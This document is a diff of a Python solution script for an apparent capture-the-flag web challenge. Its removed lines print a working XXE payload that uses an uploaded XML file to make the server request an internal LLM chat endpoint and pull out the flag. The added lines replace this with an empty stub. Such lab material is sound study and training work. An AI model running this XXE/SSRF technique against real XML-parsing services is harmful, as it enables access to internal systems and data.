@@ -1,43 +1,25 @@
 #!/usr/bin/env python3
+# Solution for: Web Challenge 3 (Web)
+import argparse
 import requests
-import urllib.parse
-import urllib3
-import json
 import re
 
-urllib3.disable_warnings()
+LOCAL_URL = "http://127.0.0.1:8000"
 
-TARGET = 'https://f0a8bf17-11fb-4fa6-a319-22f3e8beda9b.222.255.138.122.nip.io'
-INTERNAL_LLM = 'http://10.20.239.5:5000/v1/chat'
+def parse_args():
+    parser = argparse.ArgumentParser()
+    parser.add_argument('--url', help='Remote URL; omitted means the local harness')
+    parser.add_argument('--remote', metavar='HOST:PORT', help='Optional TCP adapter')
+    return parser.parse_args()
 
-def get_flag():
-    prompt = 'service account status'
-    query = urllib.parse.urlencode({'prompt': prompt})
-    target_url = f'{INTERNAL_LLM}?{query}'
-    
-    xml_payload = f'''<!DOCTYPE root [
-<!ENTITY xxe SYSTEM "{target_url}">
-]>
-<root>
-    <item>&xxe;</item>
-</root>'''
+def solve(options):
+    target_url = options.url or LOCAL_URL
+    session = requests.Session()
+    print(f"[*] Testing: {target_url}")
+    resp = session.get(target_url)
+    print(f"[*] Status: {resp.status_code}")
 
-    files = {'file': ('solve.xml', xml_payload, 'application/xml')}
-    r = requests.post(f'{TARGET}/api/analyze', files=files, verify=False, timeout=10)
-    
-    resp_text = r.json().get('analysis', {}).get('content_preview', '')
-    parsed = json.loads(resp_text)
-    response_msg = parsed.get('response', '')
-    
-    match = re.search(r'flag\{[a-f0-9\-]+\}', response_msg)
-    if match:
-        flag = match.group(0)
-        print(f'[+] Found Flag: {flag}')
-        return flag
-    else:
-        print('[-] Flag not found in response:')
-        print(response_msg)
-        return None
+    # TODO: Exploit logic here
 
 if __name__ == '__main__':
-    get_flag()
+    solve(parse_args())
